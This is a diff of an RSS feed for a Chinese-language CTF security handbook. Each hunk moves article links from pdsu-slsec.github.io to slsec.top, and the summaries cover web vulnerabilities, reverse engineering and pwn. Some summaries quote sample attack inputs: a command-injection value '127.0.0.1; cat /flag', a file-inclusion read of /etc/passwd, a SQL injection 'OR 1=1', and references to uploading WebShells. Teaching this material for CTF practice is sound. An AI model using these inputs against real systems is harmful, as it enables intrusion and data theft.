       <description>群里的消息像加密通话？这页把比赛和圈子里常说的黑话收了一遍。不用背，遇到看不懂的回来查就行。顺序大概是从“怎么称呼人”到“比赛里说什么”，再到“技术黑话”“攻防实战”和网上通用语。 黑话在不同圈子意思可能不一样，认准上下文，别在正式场合乱用。 称呼篇 比赛黑话 技术黑话 攻防实战 网上通用语</description>
       <category>CTF</category>
       <category>手册</category>
@@ -750,9 +750,9 @@
     </item>
     <item>
       <title>虚拟机与 Linux 环境搭建</title>
-      <link>https://pdsu-slsec.github.io/ctf/01-basics/linux-setup.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/01-basics/linux-setup.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">虚拟机与 Linux 环境搭建</source>
+      <link>https://slsec.top/ctf/01-basics/linux-setup.html</link>
+      <guid>https://slsec.top/ctf/01-basics/linux-setup.html</guid>
+      <source url="https://slsec.top/rss.xml">虚拟机与 Linux 环境搭建</source>
       <description>CTF 的绝大多数工具都运行在 Linux 上。你需要先搭建一个 Linux 环境。 方案选择 安装 VirtualBox + Ubuntu 22.04 第一步：下载安装 VirtualBox 前往 VirtualBox 官网 下载 Windows 版本 双击安装包，一路下一步即可 第二步：下载 Ubuntu 22.04 镜像 前往 Ubuntu 官网...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -837,9 +837,9 @@
     </item>
     <item>
       <title>Python 基础</title>
-      <link>https://pdsu-slsec.github.io/ctf/01-basics/python-basics.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/01-basics/python-basics.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Python 基础</source>
+      <link>https://slsec.top/ctf/01-basics/python-basics.html</link>
+      <guid>https://slsec.top/ctf/01-basics/python-basics.html</guid>
+      <source url="https://slsec.top/rss.xml">Python 基础</source>
       <description>CTF 中大量的脚本工作都用 Python 完成——自动化爆破、解密脚本、漏洞利用脚本。你不需要精通 Python，但需要能看懂和写出基本的脚本。 安装 Python Ubuntu 22.04 已经预装了 Python 3。验证： 基础语法速览 变量与数据类型 条件与循环 函数 字符串操作 字节与整数转换（CTF 核心操作） 文件操作 CTF 常用库 ...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1019,9 +1019,9 @@
     </item>
     <item>
       <title>Web 安全</title>
-      <link>https://pdsu-slsec.github.io/ctf/02-web/</link>
-      <guid>https://pdsu-slsec.github.io/ctf/02-web/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Web 安全</source>
+      <link>https://slsec.top/ctf/02-web/</link>
+      <guid>https://slsec.top/ctf/02-web/</guid>
+      <source url="https://slsec.top/rss.xml">Web 安全</source>
       <description>Web 安全是 CTF 中入门最快的方向，也是最贴近日常开发的赛道。你每天用的网站、填的表单、点的链接，背后都可能藏着漏洞。 本章覆盖 OWASP Top 10 中的主要漏洞类型：SQL 注入、文件上传、XSS、命令注入、文件包含、SSRF、XXE、反序列化、越权。每篇文章都有原理讲解和实际的攻击步骤，跟着做一遍比看十遍更有用。 工具方面，Burp S...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1039,9 +1039,9 @@
     </item>
     <item>
       <title>越权与逻辑漏洞</title>
-      <link>https://pdsu-slsec.github.io/ctf/02-web/access-control.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/02-web/access-control.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">越权与逻辑漏洞</source>
+      <link>https://slsec.top/ctf/02-web/access-control.html</link>
+      <guid>https://slsec.top/ctf/02-web/access-control.html</guid>
+      <source url="https://slsec.top/rss.xml">越权与逻辑漏洞</source>
       <description>越权漏洞（Broken Access Control）是 OWASP Top 10 2021 排名第一的漏洞。逻辑漏洞则是程序业务逻辑设计上的缺陷，两者在 CTF 中经常结合出现。 越权漏洞 水平越权 同级别用户访问了其他用户的数据。 测试方法： 用账号 A 登录，记录请求中的用户标识（id、uid、username） 把标识改成账号 B 的，看是否能...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1130,9 +1130,9 @@
     </item>
     <item>
       <title>命令注入</title>
-      <link>https://pdsu-slsec.github.io/ctf/02-web/command-injection.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/02-web/command-injection.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">命令注入</source>
+      <link>https://slsec.top/ctf/02-web/command-injection.html</link>
+      <guid>https://slsec.top/ctf/02-web/command-injection.html</guid>
+      <source url="https://slsec.top/rss.xml">命令注入</source>
       <description>命令注入是指攻击者通过用户输入，将操作系统命令拼接进服务器执行的命令中，从而在服务器上执行任意命令。 漏洞原理 正常输入：127.0.0.1 → 执行 ping -c 1 127.0.0.1 攻击输入：127.0.0.1; cat /flag → 执行 ping -c 1 127.0.0.1; cat /flag 常用拼接符 基础 Payload 绕过...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1152,9 +1152,9 @@
     </item>
     <item>
       <title>反序列化漏洞</title>
-      <link>https://pdsu-slsec.github.io/ctf/02-web/deserialization.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/02-web/deserialization.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">反序列化漏洞</source>
+      <link>https://slsec.top/ctf/02-web/deserialization.html</link>
+      <guid>https://slsec.top/ctf/02-web/deserialization.html</guid>
+      <source url="https://slsec.top/rss.xml">反序列化漏洞</source>
       <description>反序列化漏洞是指程序将用户可控的数据反序列化为对象，攻击者通过构造恶意序列化数据，触发程序中已有的危险代码（&amp;quot;魔术方法&amp;quot;），最终执行任意命令。 序列化与反序列化 漏洞出现在：unserialize($_GET[&amp;apos;data&amp;apos;]) — 直接反序列化用户输入。 PHP 魔术方法 PHP 在特定时机自动调用这些方法： 基础利用：POP 链 POP 链（Prop...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1178,9 +1178,9 @@
     </item>
     <item>
       <title>文件包含</title>
-      <link>https://pdsu-slsec.github.io/ctf/02-web/file-inclusion.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/02-web/file-inclusion.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">文件包含</source>
+      <link>https://slsec.top/ctf/02-web/file-inclusion.html</link>
+      <guid>https://slsec.top/ctf/02-web/file-inclusion.html</guid>
+      <source url="https://slsec.top/rss.xml">文件包含</source>
       <description>文件包含漏洞（File Inclusion）是指服务器将用户可控的参数作为文件路径，直接包含并执行该文件的内容。 漏洞原理 正常访问：?page=about.php → 包含 about.php 攻击访问：?page=/etc/passwd → 读取系统文件 本地文件包含（LFI） 读取敏感文件 路径穿越 当程序限制了目录时，用 ../ 跳出： 包含日...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1268,9 +1268,9 @@
     </item>
     <item>
       <title>文件上传</title>
-      <link>https://pdsu-slsec.github.io/ctf/02-web/file-upload.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/02-web/file-upload.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">文件上传</source>
+      <link>https://slsec.top/ctf/02-web/file-upload.html</link>
+      <guid>https://slsec.top/ctf/02-web/file-upload.html</guid>
+      <source url="https://slsec.top/rss.xml">文件上传</source>
       <description>文件上传漏洞就是：网站让你传文件，结果你传了个能执行命令的脚本上去。 原理 正常的上传流程应该检查文件类型、大小和内容。但只要有一个检查没做好，你就能传一个 WebShell 上去。 WebShell 是一段能在服务器上执行系统命令的代码。PHP 版本只需一行： 传上去之后，用蚁剑连接，就能在服务器上执行任意命令了。 常见绕过方法 1. 前端 JS 检...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1348,9 +1348,9 @@
     </item>
     <item>
       <title>SQL 注入</title>
-      <link>https://pdsu-slsec.github.io/ctf/02-web/sql-injection.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/02-web/sql-injection.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">SQL 注入</source>
+      <link>https://slsec.top/ctf/02-web/sql-injection.html</link>
+      <guid>https://slsec.top/ctf/02-web/sql-injection.html</guid>
+      <source url="https://slsec.top/rss.xml">SQL 注入</source>
       <description>SQL 注入就是把恶意的 SQL 代码塞进用户输入里，让数据库执行你想要的查询。用户输入本该只是数据，结果被当成命令执行了。 为什么会有 SQL 注入？ 后端代码直接把用户输入拼进了 SQL 语句： 如果 $id 是 1 OR 1=1，危险写法的查询就变成了 SELECT * FROM users WHERE id = 1 OR 1=1，所有数据都出来...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1431,9 +1431,9 @@
     </item>
     <item>
       <title>SSRF 服务端请求伪造</title>
-      <link>https://pdsu-slsec.github.io/ctf/02-web/ssrf.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/02-web/ssrf.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">SSRF 服务端请求伪造</source>
+      <link>https://slsec.top/ctf/02-web/ssrf.html</link>
+      <guid>https://slsec.top/ctf/02-web/ssrf.html</guid>
+      <source url="https://slsec.top/rss.xml">SSRF 服务端请求伪造</source>
       <description>SSRF（Server-Side Request Forgery，服务端请求伪造）是指攻击者让服务器代替自己发起请求，从而访问攻击者本来无法直接访问的内部资源。 漏洞原理 正常用途：?url=https://example.com/image.jpg（抓取外部图片） 攻击用途：?url=http://127.0.0.1/admin（访问内网服务） 常见...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1525,9 +1525,9 @@
     </item>
     <item>
       <title>XSS 跨站脚本</title>
-      <link>https://pdsu-slsec.github.io/ctf/02-web/xss.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/02-web/xss.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">XSS 跨站脚本</source>
+      <link>https://slsec.top/ctf/02-web/xss.html</link>
+      <guid>https://slsec.top/ctf/02-web/xss.html</guid>
+      <source url="https://slsec.top/rss.xml">XSS 跨站脚本</source>
       <description>XSS（Cross-Site Scripting，跨站脚本攻击）是指攻击者将恶意 JavaScript 代码注入到网页中，当其他用户访问该页面时，恶意代码在他们的浏览器中执行。 三种类型 反射型 XSS 恶意代码在 URL 参数中，服务器直接把参数内容输出到页面，不存储。 如果页面直接把 q 的值输出到 HTML 中，就会弹出 alert。 存储型 X...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1610,9 +1610,9 @@
     </item>
     <item>
       <title>XXE XML 外部实体注入</title>
-      <link>https://pdsu-slsec.github.io/ctf/02-web/xxe.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/02-web/xxe.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">XXE XML 外部实体注入</source>
+      <link>https://slsec.top/ctf/02-web/xxe.html</link>
+      <guid>https://slsec.top/ctf/02-web/xxe.html</guid>
+      <source url="https://slsec.top/rss.xml">XXE XML 外部实体注入</source>
       <description>XXE（XML External Entity，XML 外部实体注入）是指攻击者通过构造恶意 XML，让服务器解析外部实体，从而读取文件或发起内网请求。 漏洞原理 XML 支持&amp;quot;外部实体&amp;quot;——在 XML 里引用外部文件或 URL 的内容： 如果服务器解析了这段 XML，&amp;xxe; 就会被替换成 /etc/passwd 的内容。 基础 Payload 读...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1691,9 +1691,9 @@
     </item>
     <item>
       <title>逆向工程</title>
-      <link>https://pdsu-slsec.github.io/ctf/03-reverse/</link>
-      <guid>https://pdsu-slsec.github.io/ctf/03-reverse/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">逆向工程</source>
+      <link>https://slsec.top/ctf/03-reverse/</link>
+      <guid>https://slsec.top/ctf/03-reverse/</guid>
+      <source url="https://slsec.top/rss.xml">逆向工程</source>
       <description>逆向就是把编译好的程序翻回人能看懂的逻辑。你拿到的是一坨二进制，目标是从中找出算法、拿到 Flag。 这个方向需要一点汇编基础和耐心。IDA Pro 的 F5 键能把汇编变成伪 C 代码，大大降低了门槛——但遇到加壳、混淆、反调试的题目，还是得一步步拆。 本章从汇编基础和 ELF/PE 文件结构讲起，到静态分析、动态调试，再到算法识别、反混淆、脚本语言...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1711,9 +1711,9 @@
     </item>
     <item>
       <title>常见加密算法识别</title>
-      <link>https://pdsu-slsec.github.io/ctf/03-reverse/algorithm-recognition.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/03-reverse/algorithm-recognition.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">常见加密算法识别</source>
+      <link>https://slsec.top/ctf/03-reverse/algorithm-recognition.html</link>
+      <guid>https://slsec.top/ctf/03-reverse/algorithm-recognition.html</guid>
+      <source url="https://slsec.top/rss.xml">常见加密算法识别</source>
       <description>逆向题中经常遇到各种加密算法，能快速识别算法类型是解题的关键第一步。 识别方法 1. 特征常数识别 每种算法都有独特的魔术常数，在 IDA 里搜索这些常数就能定位算法： 2. 代码结构识别 XOR 加密： RC4： TEA： 常见算法解密脚本 XOR RC4 TEA 解密 自定义加密识别 很多 CTF 题会对标准算法做轻微修改（改常数、改轮数、改操作顺...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1729,9 +1729,9 @@
     </item>
     <item>
       <title>Android 逆向入门</title>
-      <link>https://pdsu-slsec.github.io/ctf/03-reverse/android-reverse.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/03-reverse/android-reverse.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Android 逆向入门</source>
+      <link>https://slsec.top/ctf/03-reverse/android-reverse.html</link>
+      <guid>https://slsec.top/ctf/03-reverse/android-reverse.html</guid>
+      <source url="https://slsec.top/rss.xml">Android 逆向入门</source>
       <description>Android 逆向在 CTF 中越来越常见，主要目标是 APK 文件。核心工具是 jadx，配合 frida 做动态分析。 APK 结构 静态分析 jadx 反编译 jadx-gui 使用技巧： Ctrl+F 全局搜索字符串（搜 &amp;quot;flag&amp;quot;、&amp;quot;CTF&amp;quot;、&amp;quot;password&amp;quot;） 右键 → Find Usage 追踪函数调用 Navigation → ...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -1899,9 +1899,9 @@
     </item>
     <item>
       <title>反混淆与脱壳</title>
-      <link>https://pdsu-slsec.github.io/ctf/03-reverse/anti-obfuscation.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/03-reverse/anti-obfuscation.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">反混淆与脱壳</source>
+      <link>https://slsec.top/ctf/03-reverse/anti-obfuscation.html</link>
+      <guid>https://slsec.top/ctf/03-reverse/anti-obfuscation.html</guid>
+      <source url="https://slsec.top/rss.xml">反混淆与脱壳</source>
       <description>混淆和加壳是保护程序逻辑的常见手段，也是 CTF 逆向题的常见障碍。 加壳与脱壳 &amp;quot;壳&amp;quot;是一段包裹在原程序外面的代码，运行时先解密/解压原程序，再跳转执行。 UPX 壳（最常见） 脱壳后用 IDA 重新打开即可正常分析。 手动脱壳（ESP 定律） 对于不认识的壳，用 ESP 定律： 程序入口处，壳代码先保存寄存器（pushad），此时 ESP 指向保存...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2007,9 +2007,9 @@
     </item>
     <item>
       <title>汇编语言基础</title>
-      <link>https://pdsu-slsec.github.io/ctf/03-reverse/assembly-basics.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/03-reverse/assembly-basics.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">汇编语言基础</source>
+      <link>https://slsec.top/ctf/03-reverse/assembly-basics.html</link>
+      <guid>https://slsec.top/ctf/03-reverse/assembly-basics.html</guid>
+      <source url="https://slsec.top/rss.xml">汇编语言基础</source>
       <description>逆向工程的核心是读懂汇编代码。你不需要精通汇编，但要能看懂 IDA 反汇编出来的代码。 x86-64 寄存器 System V AMD64 调用约定（Linux）： 前 6 个整数参数：rdi, rsi, rdx, rcx, r8, r9 返回值：rax 超出 6 个的参数：压栈传递 常用指令 数据传送 算术运算 位运算 比较与跳转 函数调用 常见代码...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2127,9 +2127,9 @@
     </item>
     <item>
       <title>动态调试</title>
-      <link>https://pdsu-slsec.github.io/ctf/03-reverse/dynamic-debug.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/03-reverse/dynamic-debug.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">动态调试</source>
+      <link>https://slsec.top/ctf/03-reverse/dynamic-debug.html</link>
+      <guid>https://slsec.top/ctf/03-reverse/dynamic-debug.html</guid>
+      <source url="https://slsec.top/rss.xml">动态调试</source>
       <description>静态分析看不出来的东西（加密密钥、运行时计算结果），动态调试可以直接在程序运行时观察。 GDB 基础（Linux） 常用命令 Pwndbg 增强命令 安装 Pwndbg 后额外获得： x64dbg（Windows） Windows 程序用 x64dbg 调试，界面直观，适合入门。 基本操作： 常用技巧： 右键 → 在内存窗口中转到 → 查看内存 右键寄...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2181,9 +2181,9 @@
     </item>
     <item>
       <title>Rust / Go 逆向</title>
-      <link>https://pdsu-slsec.github.io/ctf/03-reverse/highlevel-reverse.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/03-reverse/highlevel-reverse.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Rust / Go 逆向</source>
+      <link>https://slsec.top/ctf/03-reverse/highlevel-reverse.html</link>
+      <guid>https://slsec.top/ctf/03-reverse/highlevel-reverse.html</guid>
+      <source url="https://slsec.top/rss.xml">Rust / Go 逆向</source>
       <description>Rust 和 Go 越来越常见，CTF 里这两种语言编译的二进制也多了起来。它们和 C/C++ 二进制在结构上有很大不同，理解这些差异是逆向的前提。 Rust 二进制特征 编译特点 Rust 编译时默认静态链接标准库，并且会连带一些运行时（如 panic 处理、内存分配器）一起编译进去。这导致 Rust 二进制通常比等效 C 代码大。 符号表特征 Ru...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2285,9 +2285,9 @@
     </item>
     <item>
       <title>PE 与 ELF 文件格式</title>
-      <link>https://pdsu-slsec.github.io/ctf/03-reverse/pe-elf-format.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/03-reverse/pe-elf-format.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">PE 与 ELF 文件格式</source>
+      <link>https://slsec.top/ctf/03-reverse/pe-elf-format.html</link>
+      <guid>https://slsec.top/ctf/03-reverse/pe-elf-format.html</guid>
+      <source url="https://slsec.top/rss.xml">PE 与 ELF 文件格式</source>
       <description>了解可执行文件的格式，有助于理解程序的加载过程，也是脱壳、修复导入表等操作的基础。 ELF 格式（Linux） ELF（Executable and Linkable Format）是 Linux 下可执行文件、共享库、目标文件的格式。 文件结构 常用命令 PLT 和 GOT 动态链接的核心机制： Pwn 中的意义：GOT 表存放了 libc 函数的真...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2302,9 +2302,9 @@
     </item>
     <item>
       <title>脚本语言逆向</title>
-      <link>https://pdsu-slsec.github.io/ctf/03-reverse/script-reverse.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/03-reverse/script-reverse.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">脚本语言逆向</source>
+      <link>https://slsec.top/ctf/03-reverse/script-reverse.html</link>
+      <guid>https://slsec.top/ctf/03-reverse/script-reverse.html</guid>
+      <source url="https://slsec.top/rss.xml">脚本语言逆向</source>
       <description>除了 C/C++ 编译的二进制，CTF 中也经常出现 Python 字节码、Lua 脚本等脚本语言的逆向题。 Python 字节码逆向 Python 源码编译后生成 .pyc 文件（字节码），可以反编译回接近原始的 Python 代码。 反编译 .pyc 文件 手动分析字节码 当反编译工具失败时，用 dis 模块查看字节码： 输出示例： 常见混淆手段 ...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2409,9 +2409,9 @@
     </item>
     <item>
       <title>静态分析入门</title>
-      <link>https://pdsu-slsec.github.io/ctf/03-reverse/static-analysis.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/03-reverse/static-analysis.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">静态分析入门</source>
+      <link>https://slsec.top/ctf/03-reverse/static-analysis.html</link>
+      <guid>https://slsec.top/ctf/03-reverse/static-analysis.html</guid>
+      <source url="https://slsec.top/rss.xml">静态分析入门</source>
       <description>静态分析就是在不运行程序的情况下，通过阅读汇编代码或反编译出的伪 C 代码来理解程序逻辑。 工具准备 推荐入门先用 IDA Pro，熟悉后再学 Ghidra。 第一步：自己编译→反编译 这是理解逆向最快的方法——先看自己写的代码被编译成什么样子。 1. 写一段 C 代码： 2. 编译： 3. 用 IDA 打开，按 F5 看 check_password...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2461,9 +2461,9 @@
     </item>
     <item>
       <title>Windows 逆向基础</title>
-      <link>https://pdsu-slsec.github.io/ctf/03-reverse/windows-reverse.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/03-reverse/windows-reverse.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Windows 逆向基础</source>
+      <link>https://slsec.top/ctf/03-reverse/windows-reverse.html</link>
+      <guid>https://slsec.top/ctf/03-reverse/windows-reverse.html</guid>
+      <source url="https://slsec.top/rss.xml">Windows 逆向基础</source>
       <description>Windows 平台的 CTF 逆向题以 PE 可执行文件（.exe/.dll）为主，工具链与 Linux 有所不同。 工具准备 快速上手：x64dbg 基本操作 常用断点 找关键比较 反调试技术与绕过 Windows 程序常用以下反调试手段： IsDebuggerPresent 绕过：在 x64dbg 中，Options → Preferences ...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2477,9 +2477,9 @@
     </item>
     <item>
       <title>二进制安全（Pwn）</title>
-      <link>https://pdsu-slsec.github.io/ctf/04-pwn/</link>
-      <guid>https://pdsu-slsec.github.io/ctf/04-pwn/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">二进制安全（Pwn）</source>
+      <link>https://slsec.top/ctf/04-pwn/</link>
+      <guid>https://slsec.top/ctf/04-pwn/</guid>
+      <source url="https://slsec.top/rss.xml">二进制安全（Pwn）</source>
       <description>Pwn 是 CTF 中难度最高的方向，目标是通过程序的内存漏洞获取系统控制权——通常是拿到一个 shell。 入门慢是正常的。很多人在 Pwn 上卡了一两个月才开窍。但一旦开窍，那种感觉是其他方向给不了的。 本章从环境搭建开始，经过栈溢出、格式化字符串、ret2libc、ROP 进阶，一直到堆利用基础。每个知识点都依赖前一个，不建议跳着读。遇到卡壳的地...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2497,9 +2497,9 @@
     </item>
     <item>
       <title>Canary 与 PIE 绕过</title>
-      <link>https://pdsu-slsec.github.io/ctf/04-pwn/canary-pie-bypass.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/04-pwn/canary-pie-bypass.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Canary 与 PIE 绕过</source>
+      <link>https://slsec.top/ctf/04-pwn/canary-pie-bypass.html</link>
+      <guid>https://slsec.top/ctf/04-pwn/canary-pie-bypass.html</guid>
+      <source url="https://slsec.top/rss.xml">Canary 与 PIE 绕过</source>
       <description>Canary 和 PIE 是两种常见的保护机制，本节介绍它们的原理和常见绕过方法。 Canary 绕过 Canary 原理 编译器在函数返回前插入一个随机值（Canary）放在栈上，返回前检查它是否被修改： Canary 的最低字节总是 \x00（防止被 printf 等函数打印出来）。 绕过方法一：格式化字符串泄露 绕过方法二：逐字节爆破（fork ...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2514,9 +2514,9 @@
     </item>
     <item>
       <title>环境搭建</title>
-      <link>https://pdsu-slsec.github.io/ctf/04-pwn/environment.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/04-pwn/environment.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">环境搭建</source>
+      <link>https://slsec.top/ctf/04-pwn/environment.html</link>
+      <guid>https://slsec.top/ctf/04-pwn/environment.html</guid>
+      <source url="https://slsec.top/rss.xml">环境搭建</source>
       <description>Pwn 需要的工具不多，但少一个都可能卡壳。本节帮你一次性把环境配好。 你需要一台 Linux 绝大部分 Pwn 题都是 Linux 程序。推荐用虚拟机方案：VirtualBox + Ubuntu 22.04 LTS。 安装方法见。 工具安装 1. Python + Pwntools 验证： 2. GDB + Pwndbg 安装完后，启动 gdb 应该...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2549,9 +2549,9 @@
     </item>
     <item>
       <title>格式化字符串漏洞</title>
-      <link>https://pdsu-slsec.github.io/ctf/04-pwn/format-string.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/04-pwn/format-string.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">格式化字符串漏洞</source>
+      <link>https://slsec.top/ctf/04-pwn/format-string.html</link>
+      <guid>https://slsec.top/ctf/04-pwn/format-string.html</guid>
+      <source url="https://slsec.top/rss.xml">格式化字符串漏洞</source>
       <description>格式化字符串漏洞是 Pwn 方向第二常见的漏洞，危害极大——既能任意读内存，又能任意写内存。 漏洞原理 当 input = &amp;quot;%p %p %p&amp;quot; 时，printf 会把栈上的数据当作参数打印出来。 格式化字符串速查 泄露栈数据 找偏移量 任意地址读 任意地址写（%n） %n 把&amp;quot;已打印的字符数&amp;quot;写入对应参数指向的地址。 用 pwntools fmtst...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2572,9 +2572,9 @@
     </item>
     <item>
       <title>堆利用进阶</title>
-      <link>https://pdsu-slsec.github.io/ctf/04-pwn/heap-advanced.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/04-pwn/heap-advanced.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">堆利用进阶</source>
+      <link>https://slsec.top/ctf/04-pwn/heap-advanced.html</link>
+      <guid>https://slsec.top/ctf/04-pwn/heap-advanced.html</guid>
+      <source url="https://slsec.top/rss.xml">堆利用进阶</source>
       <description>在掌握堆基础（tcache poisoning、fastbin dup）之后，本节介绍更多堆利用技术。 House of Force glibc 版本限制 House of Force 仅在 glibc &amp;lt; 2.29 有效。glibc 2.29 起加入了 top chunk size 校验，阻止了此攻击。 利用 top chunk 的大小字段，通过分配...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2707,9 +2707,9 @@
     </item>
     <item>
       <title>堆利用基础</title>
-      <link>https://pdsu-slsec.github.io/ctf/04-pwn/heap-basics.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/04-pwn/heap-basics.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">堆利用基础</source>
+      <link>https://slsec.top/ctf/04-pwn/heap-basics.html</link>
+      <guid>https://slsec.top/ctf/04-pwn/heap-basics.html</guid>
+      <source url="https://slsec.top/rss.xml">堆利用基础</source>
       <description>堆漏洞是 Pwn 方向的进阶内容，难度高于栈溢出，但在 CTF 中出现频率很高。本节介绍 glibc 堆管理器的基础知识和最常见的攻击手法。 堆内存基础 堆是程序运行时动态分配的内存区域，通过 malloc/free 管理。 chunk 结构 glibc 把每块内存称为 chunk，结构如下： size 字段的最低 3 位是标志位： P（bit 0）：...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2727,9 +2727,9 @@
     </item>
     <item>
       <title>ret2libc 与 libc 泄露</title>
-      <link>https://pdsu-slsec.github.io/ctf/04-pwn/ret2libc.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/04-pwn/ret2libc.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">ret2libc 与 libc 泄露</source>
+      <link>https://slsec.top/ctf/04-pwn/ret2libc.html</link>
+      <guid>https://slsec.top/ctf/04-pwn/ret2libc.html</guid>
+      <source url="https://slsec.top/rss.xml">ret2libc 与 libc 泄露</source>
       <description>当程序开启了 NX（栈不可执行）且没有 win() 函数时，需要通过 ret2libc 技术调用 libc 中的 system(&amp;quot;/bin/sh&amp;quot;)。 为什么需要泄露 libc 开启 ASLR 后，libc 每次加载的基址都不同，system() 和 /bin/sh 的地址也随之变化。 解决方案： 利用 GOT 表泄露某个 libc 函数的真实地址 用...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2857,9 +2857,9 @@
     </item>
     <item>
       <title>ROP 进阶</title>
-      <link>https://pdsu-slsec.github.io/ctf/04-pwn/rop-advanced.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/04-pwn/rop-advanced.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">ROP 进阶</source>
+      <link>https://slsec.top/ctf/04-pwn/rop-advanced.html</link>
+      <guid>https://slsec.top/ctf/04-pwn/rop-advanced.html</guid>
+      <source url="https://slsec.top/rss.xml">ROP 进阶</source>
       <description>掌握基础 ROP 后，本节介绍几种进阶技术：ret2csu、SROP 和 ret2dlresolve。 ret2csu __libc_csu_init 是 glibc 中几乎所有 64 位程序都有的函数，其中包含两段非常有用的 gadget，可以控制 rbx、rbp、r12、r13、r14、r15 以及 rdi、rsi、rdx。 找 csu gadge...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -2981,9 +2981,9 @@
     </item>
     <item>
       <title>Shellcode 编写基础</title>
-      <link>https://pdsu-slsec.github.io/ctf/04-pwn/shellcode.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/04-pwn/shellcode.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Shellcode 编写基础</source>
+      <link>https://slsec.top/ctf/04-pwn/shellcode.html</link>
+      <guid>https://slsec.top/ctf/04-pwn/shellcode.html</guid>
+      <source url="https://slsec.top/rss.xml">Shellcode 编写基础</source>
       <description>Shellcode 是一段直接以机器码形式执行的代码，通常用于在关闭 NX 保护时直接注入并执行。 什么时候用 Shellcode 当 NX 关闭时，可以把 shellcode 写入栈或堆，然后跳转执行。 最简单的 Shellcode 手写 x64 Shellcode 利用方式 栈上执行 mmap 可执行内存 Shellcode 约束绕过 过滤了 \x...</description>
       <category>CTF</category>
